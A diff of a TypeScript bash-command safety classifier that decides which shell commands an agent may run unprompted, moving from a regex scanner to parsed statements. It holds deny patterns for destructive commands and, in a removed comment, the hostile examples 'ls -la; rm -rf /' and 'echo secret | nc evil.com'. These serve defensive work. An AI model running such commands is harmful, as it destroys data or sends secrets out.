@@ -1,10 +1,11 @@
-import { isPlainCdSegment, matchBenignRedirect } from "./bash-read-redirects.js";
+import { isPlainCdSegment } from "./bash-read-redirects.js";
+import { readShellLine, type ShellCommand, type ShellStatement } from "./bash-syntax.js";
 
 // ─── YOLO Classifier — categorize bash commands by safety level ───
 
 type BashSafetyLevel = "safe-read" | "safe-write" | "unsafe" | "dangerous";
 
-export const DANGEROUS_PATTERNS = [
+const DANGEROUS_PATTERNS = [
   /rm\s+-rf/,
   /rm\s+-r\s+\//,
   />\s*\/dev\/sd/,
@@ -28,75 +29,46 @@ export const DANGEROUS_PATTERNS = [
   /TRUNCATE\s+TABLE/i,
 ];
 
-const SAFE_READ_PATTERNS = [
-  /^(cat|head|tail|less|more|wc|stat|du|df)\s/,
-  /^(ls|tree|locate|which|whereis|type)\s/,
-  /^(grep|ag|ack|fgrep|egrep)\s/,
-  /^(node|python|ruby|go|rustc|java|javac)\s+--version/,
-  /^(npm|pnpm|yarn|cargo|pip|gem|brew)\s+(list|ls|info|show|view|outdated)(?:\s|$)/,
-  /^pwd$/,
-  /^whoami$/,
-  /^date$/,
-  /^(uname|hostname|id)\b/,
-  /^echo\s/,
-  /^env$/,
-  /^printenv(?:\s|$)/,
-];
+/** Commands that only read, whatever their arguments. */
+const READ_COMMANDS = new Set(
+  (
+    "cat head tail wc stat du df ls locate which whereis type grep fgrep egrep id uname echo " +
+    "printenv"
+  ).split(" "),
+);
+/**
+ * Commands that only read in exactly this form: `env` also runs programs, `date`
+ * sets the clock. `go` and `rustc` are absent because even to print a version they
+ * may fetch, or take from the repository, the toolchain it names.
+ */
+const READ_FORMS = new Set([
+  "pwd",
+  "whoami",
+  "date",
+  "env",
+  "node --version",
+  "python --version",
+  "ruby --version",
+  "java --version",
+  "javac --version",
+]);
 
-/** Split a command conservatively enough to validate read-only argument shapes. */
-function splitShellWords(input: string, rejectOptionExpansion = false): string[] | null {
-  const words: string[] = [];
-  let word = "";
-  let quote: "'" | '"' | null = null;
-  let hasWord = false;
-  let optionsTerminated = false;
-
-  for (let i = 0; i < input.length; i++) {
-    const ch = input[i];
-    if (quote === null && /\s/.test(ch)) {
-      if (hasWord) {
-        words.push(word);
-        if (word === "--") optionsTerminated = true;
-        word = "";
-        hasWord = false;
-      }
-      continue;
-    }
-    if (ch === "\\" && quote !== "'") {
-      const next = input[++i];
-      if (next === undefined) return null;
-      word += next;
-      hasWord = true;
-      continue;
-    }
-    // Before the option terminator, shell glob/brace expansion can introduce
-    // new options (for example a filename --pre=processor). Quoted or escaped
-    // metacharacters remain literal; rg/audit opt into this stricter check.
-    if (rejectOptionExpansion && !optionsTerminated && quote === null && /[*?[\]{}]/.test(ch)) {
-      return null;
-    }
-    // Single quotes make expansion syntax literal. Outside them, reject all
-    // parameter/command expansion rather than let expansion change a vetted
-    // git argument into an unsafe option or action at execution time.
-    if (quote !== "'" && (ch === "$" || ch === "`")) return null;
-    if (ch === "'" || ch === '"') {
-      if (quote === null) {
-        quote = ch;
-        hasWord = true;
-        continue;
-      }
-      if (quote === ch) {
-        quote = null;
-        continue;
-      }
-    }
-    word += ch;
-    hasWord = true;
+/**
+ * The words of a command whose arguments can be vetted, or null when one of them
+ * is only known at execution time and could turn into an option: a variable, or a
+ * word that starts with a wildcard or a list. After `--` names are only names, but
+ * right behind an option `--` may be that option's value.
+ */
+function literalWords({ words }: ShellCommand): string[] | null {
+  let onlyNames = false;
+  for (const [index, { text, variable, expandsAt }] of words.entries()) {
+    const canBeOption = expandsAt === 0 || (expandsAt > 0 && text.startsWith("-"));
+    if (variable || (canBeOption && !onlyNames)) return null;
+    onlyNames ||= text === "--" && !words[index - 1]?.text.startsWith("-");
   }
-
-  if (quote !== null) return null;
-  if (hasWord) words.push(word);
-  return words;
+  // A wildcard or a list can become several arguments, of which an option takes only
+  // the first as its value. Given twice, the word is vetted in both places.
+  return words.flatMap(({ text, expandsAt }) => (expandsAt < 0 ? [text] : [text, text]));
 }
 
 const FIND_READ_FLAGS = new Set([
@@ -181,10 +153,9 @@ const FIND_READ_VALUES = new Set([
   "-files0-from",
 ]);
 
-/** Normalize shell spelling before accepting a closed set of read-only find predicates. */
-function isSafeReadFindCommand(segment: string): boolean {
-  const words = splitShellWords(segment.trim(), true);
-  if (!words || words[0] !== "find" || words.includes("--")) return false;
+/** Only a closed set of read-only find predicates passes. */
+function isSafeReadFindCommand(words: string[]): boolean {
+  if (words[0] !== "find" || words.includes("--")) return false;
   // Unknown actions fail closed, including quoted/escaped/fragmented -exec,
   // -delete and every file-output action. Dynamic option expansion also asks.
   let expressionStarted = false;
@@ -353,9 +324,8 @@ function hasReadOnlyOptions(
   return true;
 }
 
-function isSafeReadRgCommand(segment: string, allowArgumentless: boolean): boolean {
-  const words = splitShellWords(segment.trim(), true);
-  if (!words || words[0] !== "rg" || (words.length === 1 && !allowArgumentless)) return false;
+function isSafeReadRgCommand(words: string[]): boolean {
+  if (words[0] !== "rg") return false;
   // In particular, --pre and --hostname-bin execute a program; they never
   // inherit safe-read status from rg's usual search behavior.
   return hasReadOnlyOptions(
@@ -368,43 +338,79 @@ function isSafeReadRgCommand(segment: string, allowArgumentless: boolean): boole
   );
 }
 
-const AUDIT_READ_FLAGS = new Set([
-  "--json",
-  "--parseable",
-  "--production",
-  "--dev",
-  "--no-dev",
-  "--offline",
-  "--prefer-offline",
-  "--ignore-scripts",
-  "--no-progress",
+const AG_READ_FLAGS = new Set([
+  "--case-sensitive",
+  "--column",
+  "--count",
+  "--files-with-matches",
+  "--files-without-matches",
+  "--hidden",
+  "--ignore-case",
+  "--invert-match",
+  "--literal",
   "--no-color",
-  "--color",
-  "--verbose",
-  "--quiet",
-  "--workspaces",
-  "--include-workspace-root",
+  "--nocolor",
+  "--nogroup",
+  "--smart-case",
+  "--stats",
+  "--vimgrep",
+  "--word-regexp",
 ]);
-const AUDIT_READ_VALUES = new Set([
-  "--audit-level",
-  "--omit",
-  "--include",
-  "--registry",
-  "--workspace",
-  "--groups",
-  "--level",
-  "--severity",
+const AG_READ_VALUES = new Set(["--depth", "--ignore", "--ignore-dir", "--max-count", "--type"]);
+const AG_READ_SHORT_FLAGS = new Set("acFfHhiLlnoQRrSsuvw".split(""));
+const AG_READ_SHORT_VALUES = new Set("ABCGgm".split(""));
+
+/** ag and ack can hand their output to a program (`--pager`, `--output`). */
+function isSafeReadAgCommand(words: string[]): boolean {
+  if (words[0] !== "ag" && words[0] !== "ack") return false;
+  return hasReadOnlyOptions(
+    words.slice(1),
+    AG_READ_FLAGS,
+    AG_READ_VALUES,
+    true,
+    AG_READ_SHORT_FLAGS,
+    AG_READ_SHORT_VALUES,
+  );
+}
+
+/** less and more can log their input to a file, load key bindings and start with a command. */
+function isSafeReadPagerCommand(words: string[]): boolean {
+  if (words[0] !== "less" && words[0] !== "more") return false;
+  const displayOption = /^(?:-[EFGIKLMNRSXefgimnrsu\d]+|\+\d+)$/;
+  return words.slice(1).every((word) => !/^[-+]/.test(word) || displayOption.test(word));
+}
+
+const TREE_READ_FLAGS = new Set([
+  "--dirsfirst",
+  "--du",
+  "--filesfirst",
+  "--gitignore",
+  "--ignore-case",
+  "--matchdirs",
+  "--noreport",
+  "--prune",
+  "--si",
 ]);
 
-function isSafeReadAuditCommand(segment: string): boolean {
-  const words = splitShellWords(segment.trim(), true);
-  if (!words || !["npm", "pnpm", "yarn", "cargo", "pip", "gem", "brew"].includes(words[0])) {
-    return false;
+/** tree writes its listing to a file with `-o`, and a file per directory with `-R`. */
+function isSafeReadTreeCommand(words: string[]): boolean {
+  if (words[0] !== "tree") return false;
+  for (let i = 1; i < words.length; i++) {
+    const word = words[i];
+    if (!word.startsWith("-") || TREE_READ_FLAGS.has(word)) continue;
+    // -L, -P and -I take the next argument even when more letters follow them, so
+    // they pass only as the last letter.
+    const letters = /^-[AaCcDdFfghiJlNnpQqrSstUuvXx]*(?:([LPI])|L\d+)?$/.exec(word);
+    if (!letters) return false;
+    if (letters[1]) i++;
   }
-  if (words[1] !== "audit") return false;
-  // audit fix / --fix / --fix=... are write actions. Only known read flags
-  // and their values pass; positional sub-actions and unknown flags ask.
-  return hasReadOnlyOptions(words.slice(2), AUDIT_READ_FLAGS, AUDIT_READ_VALUES, false);
+  return true;
+}
+
+/** An operand sets the name instead of printing it. */
+function isSafeReadHostnameCommand(words: string[]): boolean {
+  if (words[0] !== "hostname") return false;
+  return words.slice(1).every((word) => /^-[AdfIis]+$/.test(word));
 }
 
 const GIT_LIST_STANDALONE_OPTIONS = new Set([
@@ -478,9 +484,8 @@ function isSafeGitListArgs(args: string[]): boolean {
  * remote sub-actions fail closed instead of inheriting safety from the
  * subcommand name.
  */
-function isSafeReadGitCommand(segment: string): boolean {
-  const words = splitShellWords(segment.trim());
-  if (!words || words[0] !== "git") return false;
+function isSafeReadGitCommand(words: string[]): boolean {
+  if (words[0] !== "git") return false;
 
   let subcommandIndex = 1;
   while (GIT_SAFE_GLOBAL_OPTIONS.has(words[subcommandIndex])) subcommandIndex++;
@@ -514,25 +519,20 @@ function isSafeReadGitCommand(segment: string): boolean {
  * in place (`-i`). Keep the accepted expression to one numeric/end-of-file
  * address or range followed by print, and reject subsequent option arguments.
  */
-function isSafeReadSedCommand(segment: string): boolean {
-  const words = splitShellWords(segment.trim());
-  if (!words || words[0] !== "sed" || words[1] !== "-n") return false;
+function isSafeReadSedCommand(words: string[]): boolean {
+  if (words[0] !== "sed" || words[1] !== "-n") return false;
 
   const scriptIndex = words[2] === "-e" ? 3 : 2;
   const script = words[scriptIndex];
   if (!script || !/^(?:\d+|\$)(?:,(?:\d+|\$))?p$/.test(script)) return false;
 
   const files = words.slice(scriptIndex + 1);
-  if (files[0] === "--") return true;
-  // Expansion before an explicit `--` can produce sed options (for example,
-  // `*` matching a file named `-e...`). A literal path keeps its vetted shape.
-  return files.every((file) => file === "-" || (!file.startsWith("-") && !/[*?[\]{}]/.test(file)));
+  return files[0] === "--" || files.every((file) => file === "-" || !file.startsWith("-"));
 }
 
 /** file can also compile and overwrite a magic database; only vetted reads are safe. */
-function isSafeReadFileCommand(segment: string): boolean {
-  const words = splitShellWords(segment.trim(), true);
-  if (!words || words[0] !== "file" || words.length < 2) return false;
+function isSafeReadFileCommand(words: string[]): boolean {
+  if (words[0] !== "file" || words.length < 2) return false;
   const flags = new Set([
     "--brief",
     "--mime",
@@ -570,10 +570,8 @@ function isSafeReadFileCommand(segment: string): boolean {
     if (word === "-" || !word.startsWith("-")) continue;
     if (flags.has(word) || /^-[biIkLhnN0rsv]+$/.test(word)) continue;
     if (valueFlags.has(word)) {
-      if (++i >= words.length) return false;
-      // The tokenizer treats -- as ending option expansion checks. Here it is
-      // only an option value, so later globs could still introduce -C.
-      if (words[i] === "--") return false;
+      // Here `--` is the option's value and does not end the options.
+      if (++i >= words.length || words[i] === "--") return false;
       continue;
     }
     if (/^-[mMfFeP].+/.test(word)) continue;
@@ -584,17 +582,21 @@ function isSafeReadFileCommand(segment: string): boolean {
   return true;
 }
 
-function matchesSafeReadPattern(segment: string, allowArgumentless = false): boolean {
+function isSafeReadCommand(command: ShellCommand): boolean {
+  if (READ_COMMANDS.has(command.words[0].text)) return true;
+  const words = literalWords(command);
+  if (!words) return false;
   return (
-    isSafeReadFileCommand(segment) ||
-    isSafeReadGitCommand(segment) ||
-    isSafeReadFindCommand(segment) ||
-    isSafeReadSedCommand(segment) ||
-    isSafeReadRgCommand(segment, allowArgumentless) ||
-    isSafeReadAuditCommand(segment) ||
-    SAFE_READ_PATTERNS.some(
-      (pattern) => pattern.test(segment) || (allowArgumentless && pattern.test(`${segment} `)),
-    )
+    READ_FORMS.has(words.join(" ")) ||
+    isSafeReadFileCommand(words) ||
+    isSafeReadGitCommand(words) ||
+    isSafeReadFindCommand(words) ||
+    isSafeReadSedCommand(words) ||
+    isSafeReadRgCommand(words) ||
+    isSafeReadAgCommand(words) ||
+    isSafeReadPagerCommand(words) ||
+    isSafeReadTreeCommand(words) ||
+    isSafeReadHostnameCommand(words)
   );
 }
 
@@ -609,288 +611,35 @@ const SAFE_WRITE_PATTERNS = [
   /^(cp|mv)\s/,
 ];
 
-// ─── Shell metacharacter scanner ──────────────────────────────────
-//
-// A1 hardening: classifyBashCommand previously ran SAFE_READ_PATTERNS
-// against the whole command string, so `ls -la; rm -rf /` would
-// match /^ls\s/ and be returned as safe-read. We now scan the command
-// once with quote/escape awareness:
-//
-//   - top-level `;`, `&&`, `||`, newline split the command into
-//     segments. Every segment must independently classify as safe
-//     for the whole command to be safe.
-//   - command substitution (` ` ` or `$(` ) outside single quotes, redirection
-//     (`>` `>>` `<` `<<`), process substitution (`<(` `>(`), and
-//     pipe-to-shell (`| sh`, `| bash`, ...) flag the command as
-//     dangerous. The exception is the allowlisted read-only redirections
-//     in bash-read-redirects.ts (`< file`, `2>/dev/null`, `2>&1`, ...),
-//     which are stripped and recorded per segment instead.
-//   - single quotes make command-substitution syntax literal; double quotes
-//     do not. Other quoted and backslash-escaped metacharacters are ignored —
-//     `echo "a; b"` is a single segment.
-//
-// This is intentionally detection-only, not a full shell parser. We
-// only need to find unquoted metacharacters and split safely.
+/**
+ * These print, but on the way they run the repository's hooks, follow its registry
+ * settings or take the toolchain it names, as an install or a build does.
+ */
+const REPOSITORY_QUERY =
+  /^(?:(?:npm|pnpm|yarn|cargo|pip|gem|brew)\s+(?:list|ls|info|show|view|outdated|audit(?!.*fix))(?:\s|$)|(?:go|rustc)\s+--version$)/s;
 
 const PIPE_SHELL_COMMAND_RE =
   /^(sh|bash|zsh|dash|ksh|fish|python|python3|node|nodejs|ruby|perl|php)\b/;
 
-interface ScanResult {
-  segments: string[];
-  /** Parallel to `segments`: the segment had a benign redirection stripped out. */
-  redirected: boolean[];
-  dangerous: boolean;
+/** Commands that are shown as high risk. */
+export function isDangerousCommand(command: string): boolean {
+  return DANGEROUS_PATTERNS.some((pattern) => pattern.test(command));
 }
 
-/** Apply Bash line continuation before inspecting shell syntax. */
-function normalizeShellLineContinuations(input: string): string {
-  let normalized = "";
-  let quote: "'" | '"' | null = null;
-
-  for (let i = 0; i < input.length; i++) {
-    const ch = input[i];
-    const next = input[i + 1];
-
-    // Backslash-newline remains literal inside single quotes.
-    if (quote === "'") {
-      if (ch === quote) quote = null;
-      normalized += ch;
-      continue;
-    }
-
-    if (ch === "\\") {
-      if (next === "\n") {
-        i++;
-        continue;
-      }
-      if (next === "\r" && input[i + 2] === "\n") {
-        i += 2;
-        continue;
-      }
-
-      // Preserve other escapes verbatim and do not treat an escaped quote as
-      // changing the quote state used by this normalization pass.
-      normalized += ch;
-      if (next !== undefined) {
-        normalized += next;
-        i++;
-      }
-      continue;
-    }
-
-    if (ch === "'" || ch === '"') {
-      if (quote === null) quote = ch;
-      else if (quote === ch) quote = null;
-    }
-    normalized += ch;
-  }
-
-  return normalized;
-}
-
-export function scanShellCommand(input: string): ScanResult {
-  const normalizedInput = normalizeShellLineContinuations(input);
-  const segments: string[] = [];
-  const redirected: boolean[] = [];
-  let buf = "";
-  let dangerous = false;
-  let segmentRedirected = false;
-  let i = 0;
-  // Track top-level quote state. We do NOT recurse into nested
-  // command substitutions for classification — the presence of `$(`
-  // or backticks already marks the command dangerous.
-  let quote: "'" | '"' | null = null;
-
-  const flush = () => {
-    const s = buf.trim();
-    if (s.length > 0) {
-      segments.push(s);
-      redirected.push(segmentRedirected);
-    }
-    buf = "";
-    segmentRedirected = false;
-  };
-  // Strip an allowlisted read-only redirection (see bash-read-redirects.ts);
-  // the caller then requires the remaining segment to be safe-read.
-  const consumeBenignRedirect = (): boolean => {
-    const redirect = matchBenignRedirect(normalizedInput, i, buf);
-    if (!redirect) return false;
-    buf = `${buf.slice(0, buf.length - redirect.fdPrefixLength)} `;
-    segmentRedirected = true;
-    i = redirect.end;
-    return true;
-  };
-
-  while (i < normalizedInput.length) {
-    const ch = normalizedInput[i];
-    const next = normalizedInput[i + 1];
-
-    if (quote === null) {
-      // Escape: skip the next character
-      if (ch === "\\" && next !== undefined) {
-        buf += ch + next;
-        i += 2;
-        continue;
-      }
-      // Enter quote
-      if (ch === "'" || ch === '"') {
-        quote = ch;
-        buf += ch;
-        i++;
-        continue;
-      }
-      // Command substitution: backtick or $(
-      if (ch === "`" || (ch === "$" && next === "(")) {
-        dangerous = true;
-        buf += ch;
-        i++;
-        continue;
-      }
-      // Process substitution: <( or >(
-      if ((ch === "<" || ch === ">") && next === "(") {
-        dangerous = true;
-        buf += ch;
-        i++;
-        continue;
-      }
-      // Redirection
-      if (ch === ">" || ch === "<") {
-        if (consumeBenignRedirect()) continue;
-        dangerous = true;
-        buf += ch;
-        i++;
-        continue;
-      }
-      // Top-level separators
-      if (ch === ";" || ch === "\n") {
-        flush();
-        i++;
-        continue;
-      }
-      if ((ch === "&" && next === "&") || (ch === "|" && next === "|")) {
-        flush();
-        i += 2;
-        continue;
-      }
-      // `&>` redirects both streams; only a /dev/null discard is benign.
-      if (ch === "&" && next === ">") {
-        if (consumeBenignRedirect()) continue;
-        dangerous = true;
-        buf += ch;
-        i++;
-        continue;
-      }
-      // Background `&` is treated like `;`
-      if (ch === "&") {
-        flush();
-        i++;
-        continue;
-      }
-      buf += ch;
-      i++;
-      continue;
-    }
-
-    // Inside single quotes, every character other than the closing quote is
-    // literal. In particular, `$(` and backticks do not execute.
-    if (quote === "'") {
-      if (ch === quote) quote = null;
-      buf += ch;
-      i++;
-      continue;
-    }
-
-    // Inside double quotes, escapes still suppress substitution syntax, but
-    // unescaped `$(` and backticks execute and must fail closed.
-    if (ch === "\\" && next !== undefined) {
-      buf += ch + next;
-      i += 2;
-      continue;
-    }
-    if (ch === "`" || (ch === "$" && next === "(")) {
-      dangerous = true;
-      buf += ch;
-      i++;
-      continue;
-    }
-    if (ch === quote) {
-      quote = null;
-      buf += ch;
-      i++;
-      continue;
-    }
-    buf += ch;
-    i++;
-  }
-
-  flush();
-  // An unclosed quote means we stopped recognizing separators/metacharacters
-  // partway through (pipes, `;`, redirection inside the dangling quote were
-  // swallowed). Treat malformed shell syntax as dangerous rather than risk
-  // misclassifying it as safe.
-  if (quote !== null) dangerous = true;
-  return { segments, redirected, dangerous };
-}
-
-/** Split only on real shell pipes, preserving pipes inside quotes or escapes. */
-function splitUnquotedPipes(input: string): string[] {
-  const parts: string[] = [];
-  let buf = "";
-  let quote: "'" | '"' | null = null;
-
-  for (let i = 0; i < input.length; i++) {
-    const ch = input[i];
-    const next = input[i + 1];
-    if (ch === "\\" && quote !== "'" && next !== undefined) {
-      buf += ch + next;
-      i++;
-      continue;
-    }
-    if (ch === "'" || ch === '"') {
-      if (quote === null) quote = ch;
-      else if (quote === ch) quote = null;
-      buf += ch;
-      continue;
-    }
-    if (ch === "|" && quote === null) {
-      parts.push(buf.trim());
-      buf = "";
-      continue;
-    }
-    buf += ch;
-  }
-
-  parts.push(buf.trim());
-  return parts;
-}
-
-function classifySegment(segment: string): BashSafetyLevel {
-  if (DANGEROUS_PATTERNS.some((p) => p.test(segment))) return "dangerous";
-
-  // Pipe handling FIRST: every command in the pipe must independently
-  // classify as safe-read for the segment to count as safe-read. This has to
-  // run before the whole-segment SAFE_READ/SAFE_WRITE match below, because
-  // those patterns are head-anchored (e.g. /^echo\s/) and would match
-  // `echo secret | nc evil.com` on its `echo ` head while ignoring the
-  // `| nc ...` exfil tail — declaring a piped-to-network command safe-read.
-  // We did not split on `|` in the scanner because pipes are not statement
-  // boundaries; they're per-segment data flow.
-  const parts = splitUnquotedPipes(segment);
-  if (parts.length > 1) {
-    // A pipe part may be an argument-less command (`ls`, `pwd`) whose trailing
-    // space was stripped along with the `|`. Test each part both as-is (for
-    // `$`-anchored patterns like /^pwd$/) and with a trailing space appended
-    // (for `\s`-delimited patterns like /^ls\s/), so neither form is missed.
-    if (parts.slice(1).some((part) => PIPE_SHELL_COMMAND_RE.test(part))) return "dangerous";
-    const partIsSafeRead = (p: string) => matchesSafeReadPattern(p, true);
-    return parts.every(partIsSafeRead) ? "safe-read" : "unsafe";
-  }
-
-  // A segment may be an argument-less read (`ls`, `cat < file` once the
-  // redirection is stripped); test it with a trailing space like pipe parts.
-  if (matchesSafeReadPattern(segment, true)) return "safe-read";
-  if (SAFE_WRITE_PATTERNS.some((p) => p.test(segment))) return "safe-write";
-  return "unsafe";
+function classifyStatement({ commands }: ShellStatement): BashSafetyLevel | "cd" {
+  if (commands.length === 1 && isPlainCdSegment(commands[0].text)) return "cd";
+  if (commands.slice(1).some(({ text }) => PIPE_SHELL_COMMAND_RE.test(text))) return "dangerous";
+  // Every stage of a pipeline has to be a read: the last one can send away what
+  // the first one printed.
+  const others = commands.filter((command) => !isSafeReadCommand(command));
+  if (others.length === 0) return "safe-read";
+  if (others.every(({ text }) => REPOSITORY_QUERY.test(text))) return "safe-write";
+  // A redirection was only taken out for the benefit of a read.
+  if (commands.some(({ redirected }) => redirected)) return "dangerous";
+  if (commands.length > 1) return "unsafe";
+  return SAFE_WRITE_PATTERNS.some((pattern) => pattern.test(commands[0].text))
+    ? "safe-write"
+    : "unsafe";
 }
 
 const SAFETY_RANK: Record<BashSafetyLevel, number> = {
@@ -904,41 +653,32 @@ function minSafety(a: BashSafetyLevel, b: BashSafetyLevel): BashSafetyLevel {
   return SAFETY_RANK[a] <= SAFETY_RANK[b] ? a : b;
 }
 
+/**
+ * `safe-read` lets a command run without a question, so a line gets it only when
+ * all of it is understood and every command only reads whatever its lists become.
+ */
 export function classifyBashCommand(command: string): BashSafetyLevel {
-  const trimmed = command.trim();
-  if (trimmed.length === 0) return "unsafe";
+  const line = readShellLine(command);
+  if (isDangerousCommand(command) || line.known === "none") return "dangerous";
+  if (line.statements.length === 0) return "unsafe";
 
-  // Whole-command dangerous patterns (e.g. `curl ... | sh`) need to
-  // be checked against the raw text because some of them span
-  // separators we would split on.
-  if (DANGEROUS_PATTERNS.some((p) => p.test(trimmed))) return "dangerous";
-  const scan = scanShellCommand(trimmed);
-  if (scan.dangerous) return "dangerous";
-  if (scan.segments.length === 0) return "unsafe";
-
-  // Every top-level segment must independently classify. The whole
-  // command's safety is the minimum across segments. A segment that had a
-  // benign redirection stripped only keeps that allowance when it is safe-read.
-  const levels = scan.segments.map((seg, index): BashSafetyLevel | "cd" => {
-    if (isPlainCdSegment(seg)) return "cd";
-    const level = classifySegment(seg);
-    return scan.redirected[index] && level !== "safe-read" ? "dangerous" : level;
-  });
+  // Every top-level statement must independently classify. The whole command's
+  // safety is the minimum across them.
+  const levels = line.statements.map(classifyStatement);
   let overall: BashSafetyLevel = "safe-read";
-  for (const level of levels) {
-    if (level === "dangerous") return "dangerous";
-    if (level !== "cd") overall = minSafety(overall, level);
-  }
+  for (const level of levels) if (level !== "cd") overall = minSafety(overall, level);
   // `cd <plain dir>` is read-only only as a prefix of an all-read command.
   // Git after cd is excluded: another repository's config can run programs
   // (fsmonitor, textconv, pager), which is why `git -C dir` is gated too.
   if (levels.includes("cd")) {
-    const reads = scan.segments.filter((_, index) => levels[index] !== "cd");
-    const prefixOnly = levels[levels.length - 1] !== "cd" && overall === "safe-read";
-    const touchesGit = reads.some((seg) =>
-      splitUnquotedPipes(seg).some((part) => /^git(?:\s|$)/.test(part)),
+    const prefixOnly = levels.at(-1) !== "cd" && overall === "safe-read";
+    const touchesGit = line.statements.some(({ commands }) =>
+      commands.some(({ words }) => words[0].text === "git"),
     );
     if (!prefixOnly || touchesGit) overall = minSafety(overall, "unsafe");
   }
-  return overall;
+  const understood =
+    (line.known === "all" || line.known === "lists") &&
+    line.statements.every(({ background }) => !background);
+  return overall === "safe-read" && !understood ? "unsafe" : overall;
 }
